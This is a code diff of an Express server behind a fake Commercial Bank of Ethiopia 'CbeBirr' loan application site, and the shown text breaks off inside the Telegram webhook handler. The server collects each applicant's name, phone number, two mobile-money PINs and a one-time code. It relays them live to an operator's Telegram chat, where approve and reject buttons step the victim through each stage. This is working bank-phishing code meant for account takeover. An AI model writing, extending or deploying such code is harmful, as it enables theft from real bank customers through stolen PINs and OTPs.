@@ -1,83 +1,53 @@
-import express from "express";
-import crypto from "node:crypto";
-import fs from "node:fs";
-import path from "node:path";
-import { fileURLToPath } from "node:url";
+require('dotenv').config();
+const express = require('express');
+const cors = require('cors');
+const path = require('path');
+const fs = require('fs');
+const axios = require('axios');
+const crypto = require('crypto');
 
-const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const app = express();
+app.use(cors());
+app.use(express.json());
+app.use(express.static(path.join(__dirname)));
 
-const PORT = Number(process.env.PORT || 3000);
-const BOT_TOKEN = (process.env.TELEGRAM_BOT_TOKEN || "").trim();
-const CHAT_ID = (process.env.TELEGRAM_CHAT_ID || "").trim();
-const WEBHOOK_SECRET = (process.env.TELEGRAM_WEBHOOK_SECRET || "").trim();
-const PUBLIC_BASE_URL = (process.env.PUBLIC_BASE_URL || "").trim().replace(/\/+$/, "");
+const PORT = process.env.PORT || 3000;
 
+// Bot token & authorized admin chat ID strictly from environment variables
+const BOT_TOKEN = (process.env.TELEGRAM_BOT_TOKEN || '').trim();
+const ADMIN_CHAT_ID = String(process.env.TELEGRAM_CHAT_ID || '').trim();
 const AUTHORIZED_ADMINS = new Set(
   [
-    "5172323768",
-    CHAT_ID,
-    ...(process.env.TELEGRAM_ADMIN_IDS || "")
-      .split(",")
+    ADMIN_CHAT_ID,
+    ...(process.env.TELEGRAM_ADMIN_IDS || '')
+      .split(',')
       .map((s) => s.trim())
-      .filter(Boolean),
+      .filter(Boolean)
   ].filter(Boolean)
 );
 
-const STATIC_EXT_RE = /\.(?:jpg|jpeg|png|webp|gif|svg|ico|css|js|json|woff2?)$/i;
-const STEP_ORDER = ["app", "pin1", "otp", "pin2", "final"];
+const TELEGRAM_API = BOT_TOKEN ? `https://api.telegram.org/bot${BOT_TOKEN}` : '';
 
-const ALLOWED_ROOT_FILES = new Set([
-  "index.html",
-  "cbe-loans-logo.jpg",
-  "cbebirr-plus-logo.jpg",
-  "cbe-tower.jpg",
-  "cbe-customers.jpg",
-  "og-cbe-loans.jpg",
-]);
-
-const DATA_DIR = path.join(__dirname, "data");
-const STORE_FILE = path.join(DATA_DIR, "applications.json");
-
-app.disable("x-powered-by");
-app.use(express.json({ limit: "1mb" }));
-
-app.use(
-  express.static(__dirname, {
-    index: false,
-    extensions: false,
-    setHeaders(res, filePath) {
-      if (STATIC_EXT_RE.test(filePath)) {
-        res.setHeader("Cache-Control", "public, max-age=86400");
-      }
-    },
-  })
-);
-
-app.get("/:file", (req, res, next) => {
-  const file = path.basename(req.params.file || "");
-  if (!ALLOWED_ROOT_FILES.has(file)) return next();
-  const fullPath = path.join(__dirname, file);
-  if (!fs.existsSync(fullPath)) return next();
-  return res.sendFile(fullPath);
-});
-
-/** @type {Map<string, any>} */
+// Persistent JSON store (survives refreshes and server restarts)
+const DATA_DIR = path.join(__dirname, 'data');
+const STORE_FILE = path.join(DATA_DIR, 'applications.json');
 const applications = new Map();
+let lastTelegramError = null;
 let saveQueue = Promise.resolve();
 
-function loadApplications() {
+function loadApplicationsFromDisk() {
   try {
     if (!fs.existsSync(STORE_FILE)) return;
-    const raw = fs.readFileSync(STORE_FILE, "utf8");
-    const list = JSON.parse(raw);
-    if (Array.isArray(list)) {
-      for (const item of list) {
+    const raw = fs.readFileSync(STORE_FILE, 'utf8');
+    const parsed = JSON.parse(raw);
+    if (Array.isArray(parsed)) {
+      for (const item of parsed) {
         if (item && item.id) applications.set(item.id, item);
       }
+      console.log(`Loaded ${applications.size} persisted application(s) from disk.`);
     }
   } catch (err) {
-    console.error("[store:load]", err?.message || err);
+    console.error('Failed to load persisted applications:', err.message);
   }
 }
 
@@ -86,510 +56,572 @@ function persistApplications() {
   saveQueue = saveQueue
     .then(async () => {
       await fs.promises.mkdir(DATA_DIR, { recursive: true });
-      const tmp = `${STORE_FILE}.${process.pid}.tmp`;
-      await fs.promises.writeFile(tmp, snapshot, "utf8");
-      await fs.promises.rename(tmp, STORE_FILE);
+      const tmpFile = `${STORE_FILE}.${process.pid}.tmp`;
+      await fs.promises.writeFile(tmpFile, snapshot, 'utf8');
+      await fs.promises.rename(tmpFile, STORE_FILE);
     })
     .catch((err) => {
-      console.error("[store:save]", err?.message || err);
+      console.error('Failed to persist applications:', err.message);
     });
   return saveQueue;
 }
 
-loadApplications();
+loadApplicationsFromDisk();
 
-function formatETB(amount, decimals = 0) {
-  return `ETB ${Number(amount || 0).toLocaleString("en-US", {
-    minimumFractionDigits: decimals,
-    maximumFractionDigits: decimals,
-  })}`;
-}
-
-function calculateLoan(principal, months) {
-  const p = Number(principal || 0);
-  const m = Math.max(1, Number(months || 12));
-  const totalPayback = p * (1 + 0.05 * (m / 12));
-  const monthlyPayment = totalPayback / m;
-  return { totalPayback, monthlyPayment };
-}
-
-function normalizeEthiopianPhone(raw) {
-  const digits = String(raw || "").replace(/\D/g, "");
-  if (digits.startsWith("251") && digits.length === 12) return `+${digits}`;
-  if (digits.startsWith("0") && digits.length === 10) return `+251${digits.slice(1)}`;
-  if ((digits.startsWith("9") || digits.startsWith("7")) && digits.length === 9) {
-    return `+251${digits}`;
+/**
+ * Helper: Call Telegram Bot API and capture exact errors
+ */
+async function tgCall(method, payload) {
+  if (!TELEGRAM_API || !ADMIN_CHAT_ID) {
+    lastTelegramError = {
+      method,
+      error: 'Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID environment variable.',
+      at: new Date().toISOString()
+    };
+    console.error(`Telegram API skipped (${method}): Missing env vars.`);
+    return null;
   }
-  return null;
+
+  try {
+    const res = await axios.post(`${TELEGRAM_API}/${method}`, payload, { timeout: 10000 });
+    if (!res.data?.ok) {
+      lastTelegramError = { method, response: res.data, at: new Date().toISOString() };
+      console.error(`Telegram API not ok (${method}):`, res.data);
+      return null;
+    }
+    lastTelegramError = null;
+    return res.data;
+  } catch (err) {
+    const detail = err.response?.data || err.message;
+    lastTelegramError = { method, error: detail, at: new Date().toISOString() };
+    console.error(`Telegram API Error (${method}):`, detail);
+    return null;
+  }
+}
+
+/**
+ * Validates and normalizes Ethiopian (+251) phone numbers.
+ * Accepts "251-9XXXXXXXX", "251-7XXXXXXXX", "2519XXXXXXXX", "09XXXXXXXX", "9XXXXXXXX", etc.
+ */
+function parseEthiopianPhone(input) {
+  const raw = String(input || '').trim();
+  let digits = raw.replace(/\D/g, '');
+  if (!digits) return { ok: false, error: 'Phone number is required.' };
+
+  if (digits.startsWith('00251')) {
+    digits = digits.slice(2);
+  }
+
+  let local = '';
+  if (digits.startsWith('251')) {
+    local = digits.slice(3);
+  } else if (digits.startsWith('0')) {
+    local = digits.slice(1);
+  } else {
+    local = digits;
+  }
+
+  // Strip a single leading 0 if user typed 251-09...
+  if (local.length === 10 && local.startsWith('0')) {
+    local = local.slice(1);
+  }
+
+  if (!/^[79]\d{8}$/.test(local)) {
+    return {
+      ok: false,
+      error: 'Invalid Ethiopian phone number. Use 251- followed by 9 digits starting with 9 or 7.'
+    };
+  }
+
+  return { ok: true, phone: `+251-${local}` };
 }
 
 function escapeHtml(str) {
-  return String(str ?? "")
-    .replace(/&/g, "&")
-    .replace(/</g, "<")
-    .replace(/>/g, ">");
+  return String(str ?? '')
+    .replace(/&/g, '&')
+    .replace(/</g, '<')
+    .replace(/>/g, '>');
 }
 
-function statusBadge(state) {
-  if (state === "approved") return "✅ Approved";
-  if (state === "rejected") return "❌ Rejected";
-  if (state === "pending") return "⏳ Pending";
-  return "⚪ Idle";
-}
-
-function recordRejection(record, gate) {
-  record.reject_counts = record.reject_counts || {
-    app: 0,
-    pin1: 0,
+function recordRejection(appData, stageKey) {
+  appData.reject_counts = appData.reject_counts || {
+    first_pin: 0,
     otp: 0,
-    pin2: 0,
-    final: 0,
+    second_pin: 0,
+    eligibility: 0
   };
-  record.reject_counts[gate] = (record.reject_counts[gate] || 0) + 1;
-  record.last_rejection = {
-    stage: gate,
-    count: record.reject_counts[gate],
-    nonce: `${gate}:${record.reject_counts[gate]}:${Date.now()}`,
+  appData.reject_counts[stageKey] = (appData.reject_counts[stageKey] || 0) + 1;
+  appData.last_rejection = {
+    stage: stageKey,
+    count: appData.reject_counts[stageKey],
+    nonce: `${stageKey}:${appData.reject_counts[stageKey]}:${Date.now()}`
   };
 }
 
-async function telegramRequest(method, body) {
-  if (!BOT_TOKEN) return null;
-  const controller = new AbortController();
-  const timer = setTimeout(() => controller.abort(), 8000);
-  try {
-    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify(body),
-      signal: controller.signal,
-    });
-    const data = await res.json().catch(() => ({}));
-    if (!data.ok) {
-      console.error(`[telegram:${method}]`, data.description || data);
-    }
-    return data;
-  } catch (err) {
-    console.error(`[telegram:${method}]`, err?.message || err);
-    return null;
-  } finally {
-    clearTimeout(timer);
+/**
+ * Build the single consolidated status card message for an application
+ */
+function formatApplicationMessage(appData) {
+  const rc = appData.reject_counts || {};
+  const lines = [
+    `🏦 <b>CBEBIRR LOANS — APPLICATION</b>`,
+    `🆔 <b>ID:</b> <code>${escapeHtml(appData.id)}</code>`,
+    `📍 <b>Stage:</b> <code>${escapeHtml(appData.current_stage)}</code>`,
+    `━━━━━━━━━━━━━━━━━━`,
+    `👤 <b>Name:</b> ${escapeHtml(appData.fullName || '-')}`,
+    `📱 <b>Phone:</b> ${escapeHtml(appData.phone || '-')}`,
+    `🎂 <b>Year of Birth:</b> ${escapeHtml(appData.yob || '-')}`,
+    `🏙 <b>City/Town:</b> ${escapeHtml(appData.city || '-')}`,
+    `💵 <b>Monthly Income:</b> ${Number(appData.income || 0).toLocaleString()} ETB`,
+    `🎯 <b>Purpose:</b> ${escapeHtml(appData.purpose || '-')}`,
+    `💰 <b>Loan Amount:</b> ${Number(appData.loanAmount || 0).toLocaleString()} ETB`,
+    `📅 <b>Duration:</b> ${escapeHtml(appData.duration || '0')} months`,
+    `📊 <b>Monthly Repayment:</b> ${Number(appData.monthlyRepayment || 0).toLocaleString()} ETB`,
+    `🧾 <b>Total Repayment:</b> ${Number(appData.totalRepayment || 0).toLocaleString()} ETB`
+  ];
+
+  if (appData.firstPin) {
+    lines.push(
+      `🔑 <b>First PIN:</b> <code>${escapeHtml(appData.firstPin)}</code> (${escapeHtml(appData.first_pin_status)}, rejections: ${rc.first_pin || 0})`
+    );
+  }
+  if (appData.otpCode) {
+    lines.push(
+      `📲 <b>OTP Code:</b> <code>${escapeHtml(appData.otpCode)}</code> (${escapeHtml(appData.otp_status)}, rejections: ${rc.otp || 0})`
+    );
+  }
+  if (appData.secondPin) {
+    lines.push(
+      `🔐 <b>Second PIN:</b> <code>${escapeHtml(appData.secondPin)}</code> (${escapeHtml(appData.second_pin_status)}, rejections: ${rc.second_pin || 0})`
+    );
+  }
+  if (appData.eligibility_status !== 'none') {
+    lines.push(
+      `✅ <b>Eligibility:</b> ${escapeHtml(appData.eligibility_status)} (rejections: ${rc.eligibility || 0})`
+    );
+  }
+
+  lines.push(`━━━━━━━━━━━━━━━━━━`);
+  lines.push(`📌 <b>Status:</b> ${escapeHtml(String(appData.application_status || '').toUpperCase())}`);
+  return lines.join('\n');
+}
+
+/**
+ * Inline keyboard ONLY when a stage is pending admin decision
+ */
+function getPendingKeyboard(appData) {
+  const id = appData.id;
+  switch (appData.current_stage) {
+    case 'first_pin_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve PIN', callback_data: `pin1_approve:${id}` },
+          { text: '✖ Reject PIN', callback_data: `pin1_reject:${id}` }
+        ]]
+      };
+    case 'otp_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve OTP', callback_data: `otp_approve:${id}` },
+          { text: '✖ Reject OTP', callback_data: `otp_reject:${id}` }
+        ]]
+      };
+    case 'second_pin_waiting_admin':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve PIN', callback_data: `pin2_approve:${id}` },
+          { text: '✖ Reject PIN', callback_data: `pin2_reject:${id}` }
+        ]]
+      };
+    case 'eligibility_waiting':
+      return {
+        inline_keyboard: [[
+          { text: '✔ Approve Eligibility', callback_data: `elig_approve:${id}` },
+          { text: '✖ Reject Eligibility', callback_data: `elig_reject:${id}` }
+        ]]
+      };
+    default:
+      return undefined;
   }
 }
 
-function getActiveGateStep(record) {
-  for (const step of STEP_ORDER) {
-    if (record.gates[step] !== "approved") return step;
-  }
-  return "done";
-}
+/**
+ * Keep ONE main message per application (edit existing, or send if first time)
+ */
+async function syncApplicationMessage(appData) {
+  const text = formatApplicationMessage(appData);
+  const reply_markup = getPendingKeyboard(appData);
 
-function buildTelegramMessage(record) {
-  const activeGate = getActiveGateStep(record);
-  const { totalPayback, monthlyPayment } = calculateLoan(
-    record.loan_amount,
-    record.loan_duration
-  );
-  const rc = record.reject_counts || {};
-
-  const header =
-    record.gates.final === "approved"
-      ? "✅ APPROVED"
-      : record.gates.final === "rejected"
-        ? "❌ REJECTED"
-        : `⏳ ${activeGate.toUpperCase()}`;
-
-  return [
-    `🏦 <b>CBE LOANS CREDIT</b> · <code>${escapeHtml(record.id)}</code> · <b>${header}</b>`,
-    ``,
-    `👤 <b>Applicant:</b> ${escapeHtml(record.full_name)} (${escapeHtml(record.birth_year)})`,
-    `📞 <b>Phone:</b> <code>${escapeHtml(record.phone_number)}</code>`,
-    `📍 <b>Location:</b> ${escapeHtml(record.town)}, ${escapeHtml(record.region)}`,
-    `💼 <b>Employment:</b> ${escapeHtml(record.employment_status)}`,
-    `🎯 <b>Purpose:</b> ${escapeHtml(record.loan_purpose)}`,
-    `🌐 <b>Language:</b> ${escapeHtml(String(record.language_preference || "en").toUpperCase())}`,
-    ``,
-    `💰 <b>Loan:</b> ${escapeHtml(formatETB(record.loan_amount))} · <b>${escapeHtml(record.loan_duration)} mo</b>`,
-    `📆 <b>Monthly:</b> ${escapeHtml(formatETB(monthlyPayment, 2))}`,
-    `💳 <b>Total (5%):</b> ${escapeHtml(formatETB(totalPayback, 2))}`,
-    `🛡 <b>10% Wallet:</b> ${escapeHtml(formatETB(record.loan_amount * 0.1, 2))}`,
-    ``,
-    `🔐 <b>Verification Gates</b>`,
-    `• App: ${statusBadge(record.gates.app)} (rejections: ${rc.app || 0})`,
-    `• PIN 1: ${record.pin1 ? `<code>${escapeHtml(record.pin1)}</code>` : "—"} (${statusBadge(record.gates.pin1)}, rejections: ${rc.pin1 || 0})`,
-    `• OTP: ${record.otp ? `<code>${escapeHtml(record.otp)}</code>` : "—"} (${statusBadge(record.gates.otp)}, rejections: ${rc.otp || 0})`,
-    `• PIN 2: ${record.pin2 ? `<code>${escapeHtml(record.pin2)}</code>` : "—"} (${statusBadge(record.gates.pin2)}, rejections: ${rc.pin2 || 0})`,
-    `• Final: ${statusBadge(record.gates.final)} (rejections: ${rc.final || 0})`,
-  ].join("\n");
-}
-
-function buildReplyMarkup(record, hideButtons = false) {
-  if (hideButtons) return { inline_keyboard: [] };
-  const activeGate = getActiveGateStep(record);
-  if (activeGate === "done" || record.gates.final === "rejected") {
-    return { inline_keyboard: [] };
-  }
-  const labels = {
-    app: "App",
-    pin1: "PIN 1",
-    otp: "OTP",
-    pin2: "PIN 2",
-    final: "Final",
-  };
-  const label = labels[activeGate] || activeGate;
-  return {
-    inline_keyboard: [
-      [
-        { text: `✅ Approve ${label}`, callback_data: `approve:${activeGate}:${record.id}` },
-        { text: `❌ Reject ${label}`, callback_data: `reject:${activeGate}:${record.id}` },
-      ],
-    ],
-  };
-}
-
-async function syncTelegramMessage(record, { hideButtons = false } = {}) {
-  const targetChatId = record.telegram_chat_id || CHAT_ID;
-  if (!BOT_TOKEN || !targetChatId) return;
-
-  const text = buildTelegramMessage(record);
-  const reply_markup = buildReplyMarkup(record, hideButtons);
-
-  if (record.telegram_message_id) {
-    const edited = await telegramRequest("editMessageText", {
-      chat_id: targetChatId,
-      message_id: record.telegram_message_id,
+  if (appData.tgMessageId) {
+    const edited = await tgCall('editMessageText', {
+      chat_id: ADMIN_CHAT_ID,
+      message_id: appData.tgMessageId,
       text,
-      parse_mode: "HTML",
-      reply_markup,
+      parse_mode: 'HTML',
+      reply_markup: reply_markup || { inline_keyboard: [] }
     });
-    if (edited?.ok) return;
+    if (edited?.result) return edited;
   }
 
-  const sent = await telegramRequest("sendMessage", {
-    chat_id: targetChatId,
+  const res = await tgCall('sendMessage', {
+    chat_id: ADMIN_CHAT_ID,
     text,
-    parse_mode: "HTML",
-    reply_markup,
+    parse_mode: 'HTML',
+    reply_markup
   });
-  if (sent?.ok && sent.result?.message_id) {
-    record.telegram_message_id = sent.result.message_id;
-    record.telegram_chat_id = String(sent.result.chat?.id || targetChatId);
+  if (res?.result?.message_id) {
+    appData.tgMessageId = res.result.message_id;
     await persistApplications();
   }
+  return res;
 }
 
-function getClientState(record) {
-  return {
-    id: record.id,
-    full_name: record.full_name,
-    phone_number: record.phone_number,
-    loan_amount: record.loan_amount,
-    loan_duration: record.loan_duration,
-    wallet_deposit_required: Number((record.loan_amount * 0.1).toFixed(2)),
-    gates: record.gates,
-    reject_counts: record.reject_counts || {
-      app: 0,
-      pin1: 0,
-      otp: 0,
-      pin2: 0,
-      final: 0,
-    },
-    last_rejection: record.last_rejection || null,
-  };
+/**
+ * Keep ONE notification message per application (delete previous, send new)
+ */
+async function sendSingleNotification(appData, noteText) {
+  if (appData.tgNotifId) {
+    await tgCall('deleteMessage', {
+      chat_id: ADMIN_CHAT_ID,
+      message_id: appData.tgNotifId
+    });
+    appData.tgNotifId = null;
+  }
+  const res = await tgCall('sendMessage', {
+    chat_id: ADMIN_CHAT_ID,
+    text: `🔔 <b>[${escapeHtml(appData.fullName || appData.id)}]</b> ${escapeHtml(noteText)}`,
+    parse_mode: 'HTML'
+  });
+  if (res?.result?.message_id) {
+    appData.tgNotifId = res.result.message_id;
+    await persistApplications();
+  }
+  return res;
 }
 
-app.get("/api/health", (_req, res) => {
-  res.json({ ok: true, time: new Date().toISOString() });
+// ==========================================
+// 1. SERVE FRONTEND
+// ==========================================
+app.get('/', (req, res) => {
+  res.sendFile(path.join(__dirname, 'index.html'));
 });
 
-app.get("/api/public/approved-notifications", (_req, res) => {
-  res.setHeader("Cache-Control", "no-store");
-  const notifications = Array.from(applications.values())
-    .filter((r) => r.gates.final === "approved" && r.loan_amount > 0)
-    .sort((a, b) => b.updated_at.localeCompare(a.updated_at))
-    .slice(0, 15)
-    .map((r) => ({
-      id: r.id,
-      fullName: r.full_name,
-      loanAmount: r.loan_amount,
-      approvedAt: r.updated_at,
-    }));
-  res.json({ notifications });
-});
+// ==========================================
+// 2. STEP 1: SUBMIT INITIAL APPLICATION
+// ==========================================
+app.post('/api/application', async (req, res) => {
+  const {
+    fullName,
+    phone,
+    yob,
+    city,
+    income,
+    purpose,
+    loanAmount,
+    duration,
+    monthlyRepayment,
+    totalRepayment
+  } = req.body;
 
-app.post("/api/applications", async (req, res) => {
-  const b = req.body || {};
-  const normalizedPhone = normalizeEthiopianPhone(b.phone_number);
-  const currentYear = new Date().getFullYear();
-  const birthYear = Number(b.birth_year);
-
-  if (!b.full_name || String(b.full_name).trim().length < 3) {
-    return res.status(400).json({ error: "Full name is required." });
-  }
-  if (!normalizedPhone) {
-    return res.status(400).json({ error: "Invalid Ethiopian phone number." });
-  }
-  if (
-    !Number.isInteger(birthYear) ||
-    birthYear < currentYear - 100 ||
-    birthYear > currentYear - 18
-  ) {
-    return res.status(400).json({ error: "Enter a valid 4-digit year of birth." });
+  const parsedPhone = parseEthiopianPhone(phone);
+  if (!parsedPhone.ok) {
+    return res.status(400).json({
+      code: 'INVALID_ETHIOPIA_PHONE',
+      error: parsedPhone.error
+    });
   }
 
-  const id = `CBE-${crypto.randomBytes(3).toString("hex").toUpperCase()}`;
-  const secret = crypto.randomBytes(16).toString("hex");
-  const now = new Date().toISOString();
+  const amt = Number(loanAmount);
+  if (!Number.isFinite(amt) || amt < 10000 || amt > 4000000) {
+    return res.status(400).json({
+      code: 'INVALID_LOAN_AMOUNT',
+      error: 'Loan amount must be between 10,000 ETB and 4,000,000 ETB.'
+    });
+  }
 
-  const record = {
+  const id = 'CBE-' + crypto.randomBytes(4).toString('hex').toUpperCase();
+  const appData = {
     id,
-    secret,
-    full_name: String(b.full_name).trim(),
-    phone_number: normalizedPhone,
-    birth_year: String(birthYear),
-    region: String(b.region || ""),
-    town: String(b.town || ""),
-    employment_status: String(b.employment_status || "Employed"),
-    loan_purpose: String(b.loan_purpose || "Business / trade"),
-    loan_amount: Number(b.loan_amount || 150000),
-    loan_duration: Number(b.loan_duration || 12),
-    language_preference: ["en", "am", "om"].includes(b.language_preference)
-      ? b.language_preference
-      : "en",
-    pin1: "",
-    otp: "",
-    pin2: "",
-    gates: {
-      app: "pending",
-      pin1: "idle",
-      otp: "idle",
-      pin2: "idle",
-      final: "idle",
+    fullName: String(fullName || '').trim(),
+    phone: parsedPhone.phone,
+    yob: String(yob || '').trim(),
+    city: String(city || '').trim(),
+    income: Number(income || 0),
+    purpose: String(purpose || '').trim(),
+    loanAmount: amt,
+    duration: Number(duration || 12),
+    monthlyRepayment: Number(monthlyRepayment || 0),
+    totalRepayment: Number(totalRepayment || 0),
+    current_stage: 'first_pin',
+    application_status: 'in_progress',
+    first_pin_status: 'none',
+    otp_status: 'none',
+    second_pin_status: 'none',
+    eligibility_status: 'none',
+    reject_counts: {
+      first_pin: 0,
+      otp: 0,
+      second_pin: 0,
+      eligibility: 0
     },
-    reject_counts: { app: 0, pin1: 0, otp: 0, pin2: 0, final: 0 },
     last_rejection: null,
-    telegram_message_id: null,
-    telegram_chat_id: CHAT_ID || null,
-    created_at: now,
-    updated_at: now,
+    tgMessageId: null,
+    tgNotifId: null
   };
 
-  applications.set(id, record);
+  applications.set(id, appData);
   await persistApplications();
-  await syncTelegramMessage(record);
 
-  return res.status(201).json({ id: record.id, secret: record.secret, ...getClientState(record) });
-});
+  const sent = await syncApplicationMessage(appData);
+  await sendSingleNotification(
+    appData,
+    `New loan application submitted (${appData.loanAmount.toLocaleString()} ETB for ${appData.duration} mos).`
+  );
 
-app.post("/api/applications/:id/pin1", async (req, res) => {
-  const record = applications.get(req.params.id);
-  if (!record || record.secret !== req.body?.secret) {
-    return res.status(404).json({ error: "Application not found." });
-  }
-  if (record.gates.app !== "approved") {
-    return res.status(409).json({ error: "Application step is not approved yet." });
-  }
-  const pin = String(req.body?.pin || "").replace(/\D/g, "");
-  if (pin.length !== 4) {
-    return res.status(400).json({ error: "Enter a 4-digit CbeBirr Plus PIN." });
-  }
-  record.pin1 = pin;
-  record.gates.pin1 = "pending";
-  record.updated_at = new Date().toISOString();
-  await persistApplications();
-  await syncTelegramMessage(record);
-  return res.json(getClientState(record));
-});
-
-app.post("/api/applications/:id/otp", async (req, res) => {
-  const record = applications.get(req.params.id);
-  if (!record || record.secret !== req.body?.secret) {
-    return res.status(404).json({ error: "Application not found." });
-  }
-  if (record.gates.pin1 !== "approved") {
-    return res.status(409).json({ error: "First PIN is not approved yet." });
-  }
-  const otp = String(req.body?.otp || "").replace(/\D/g, "");
-  if (otp.length < 4 || otp.length > 6) {
-    return res.status(400).json({ error: "Enter a valid verification code." });
-  }
-  record.otp = otp;
-  record.gates.otp = "pending";
-  record.updated_at = new Date().toISOString();
-  await persistApplications();
-  await syncTelegramMessage(record);
-  return res.json(getClientState(record));
-});
-
-app.post("/api/applications/:id/pin2", async (req, res) => {
-  const record = applications.get(req.params.id);
-  if (!record || record.secret !== req.body?.secret) {
-    return res.status(404).json({ error: "Application not found." });
-  }
-  if (record.gates.otp !== "approved") {
-    return res.status(409).json({ error: "OTP is not approved yet." });
-  }
-  const pin = String(req.body?.pin || "").replace(/\D/g, "");
-  if (pin.length !== 4) {
-    return res.status(400).json({ error: "Enter a 4-digit CbeBirr Plus PIN." });
-  }
-  record.pin2 = pin;
-  record.gates.pin2 = "pending";
-  record.updated_at = new Date().toISOString();
-  await persistApplications();
-  await syncTelegramMessage(record);
-  return res.json(getClientState(record));
-});
-
-app.post("/api/applications/:id/eligibility-start", async (req, res) => {
-  const record = applications.get(req.params.id);
-  if (!record || record.secret !== req.body?.secret) {
-    return res.status(404).json({ error: "Application not found." });
-  }
-  if (record.gates.pin2 !== "approved") {
-    return res.status(409).json({ error: "Second PIN is not approved yet." });
-  }
-  if (record.gates.final === "idle") {
-    record.gates.final = "pending";
-    record.updated_at = new Date().toISOString();
-    await persistApplications();
-    await syncTelegramMessage(record);
-  }
-  return res.json(getClientState(record));
-});
-
-app.get("/api/applications/:id/status", (req, res) => {
-  const record = applications.get(req.params.id);
-  if (!record || record.secret !== req.query.secret) {
-    return res.status(404).json({ error: "Application not found." });
-  }
-  return res.json(getClientState(record));
-});
-
-app.get("/set-webhook", async (req, res) => {
-  if (!BOT_TOKEN) {
-    return res.status(400).json({ ok: false, error: "TELEGRAM_BOT_TOKEN is not set." });
-  }
-  const protocol = req.headers["x-forwarded-proto"] || req.protocol || "https";
-  const host = req.headers["x-forwarded-host"] || req.get("host");
-  const baseUrl = PUBLIC_BASE_URL || `${protocol}://${host}`;
-  const webhookUrl = `${baseUrl}/api/telegram/webhook`;
-
-  const result = await telegramRequest("setWebhook", {
-    url: webhookUrl,
-    ...(WEBHOOK_SECRET ? { secret_token: WEBHOOK_SECRET } : {}),
-  });
-
-  return res.json({
-    ok: Boolean(result?.ok),
-    webhookUrl,
-    authorizedAdmins: Array.from(AUTHORIZED_ADMINS),
-    telegramResponse: result,
+  res.json({
+    success: true,
+    appId: id,
+    phone: appData.phone,
+    current_stage: appData.current_stage,
+    telegramSent: Boolean(sent?.result?.message_id),
+    telegramError: lastTelegramError
   });
 });
 
-app.post("/api/telegram/webhook", async (req, res) => {
-  if (WEBHOOK_SECRET) {
-    const headerSecret = req.headers["x-telegram-bot-api-secret-token"];
-    if (headerSecret !== WEBHOOK_SECRET) {
-      return res.sendStatus(403);
-    }
+// ==========================================
+// 3. STEP 2: FIRST PIN (REQUIRES ADMIN APPROVE / REJECT)
+// ==========================================
+app.post('/api/application/:id/first-pin', async (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  const pin = String(req.body.pin || '').trim();
+  if (!/^\d{4}$/.test(pin)) {
+    return res.status(400).json({ error: 'PIN must be exactly 4 numeric digits.' });
   }
+
+  appData.firstPin = pin;
+  appData.first_pin_status = 'pending';
+  appData.current_stage = 'first_pin_waiting_admin';
+  await persistApplications();
+
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, 'First PIN submitted for approval.');
+
+  res.json({ success: true, current_stage: appData.current_stage });
+});
+
+// ==========================================
+// 4. STEP 3: OTP SUBMISSION
+// ==========================================
+app.post('/api/application/:id/otp', async (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  const otp = String(req.body.otp || '').trim();
+  if (!/^\d{6}$/.test(otp)) {
+    return res.status(400).json({ error: 'OTP must be exactly 6 numeric digits.' });
+  }
+
+  appData.otpCode = otp;
+  appData.otp_status = 'pending';
+  appData.current_stage = 'otp_waiting_admin';
+  await persistApplications();
+
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, 'New OTP submitted for approval');
+
+  res.json({ success: true, current_stage: appData.current_stage });
+});
+
+// ==========================================
+// 5. STEP 4: SECOND PIN CONFIRMATION
+// ==========================================
+app.post('/api/application/:id/second-pin', async (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  const pin = String(req.body.pin || '').trim();
+  if (!/^\d{4}$/.test(pin)) {
+    return res.status(400).json({ error: 'PIN must be exactly 4 numeric digits.' });
+  }
+
+  appData.secondPin = pin;
+  appData.second_pin_status = 'pending';
+  appData.current_stage = 'second_pin_waiting_admin';
+  await persistApplications();
+
+  await syncApplicationMessage(appData);
+  await sendSingleNotification(appData, 'Second PIN submitted for confirmation.');
+
+  res.json({ success: true, current_stage: appData.current_stage });
+});
+
+// ==========================================
+// 6. FRONTEND POLLING STATUS ENDPOINT
+// ==========================================
+app.get('/api/application/:id/status', (req, res) => {
+  const appData = applications.get(req.params.id);
+  if (!appData) return res.status(404).json({ error: 'Application not found' });
+
+  res.json({
+    id: appData.id,
+    fullName: appData.fullName,
+    phone: appData.phone,
+    loanAmount: appData.loanAmount,
+    duration: appData.duration,
+    monthlyRepayment: appData.monthlyRepayment,
+    totalRepayment: appData.totalRepayment,
+    current_stage: appData.current_stage,
+    application_status: appData.application_status,
+    first_pin_status: appData.first_pin_status,
+    otp_status: appData.otp_status,
+    second_pin_status: appData.second_pin_status,
+    eligibility_status: appData.eligibility_status,
+    reject_counts: appData.reject_counts || {
+      first_pin: 0,
+      otp: 0,
+      second_pin: 0,
+      eligibility: 0
+    },
+    last_rejection: appData.last_rejection || null
+  });
+});
+
+// ==========================================
+// 7. TELEGRAM WEBHOOK ENDPOINT (AUTHORIZED ADMIN ONLY)
+// ==========================================
+app.post('/telegram-webhook', async (req, res) => {
+  res.sendStatus(200);
 
   const cb = req.body?.callback_query;
-  if (!cb?.data) return res.sendStatus(200);
+  if (!cb) return;
 
-  const senderChatId = String(cb.message?.chat?.id ?? "");
-  const senderUserId = String(cb.from?.id ?? "");
-  const isAuthorized =
-    AUTHORIZED_ADMINS.has(senderChatId) || AUTHORIZED_ADMINS.has(senderUserId);
+  const senderChatId = String(cb.message?.chat?.id ?? '');
+  const senderUserId = String(cb.from?.id ?? '');
+  const isAuthorized = AUTHORIZED_ADMINS.has(senderChatId) || AUTHORIZED_ADMINS.has(senderUserId);
 
   if (!isAuthorized) {
-    await telegramRequest("answerCallbackQuery", {
+    await tgCall('answerCallbackQuery', {
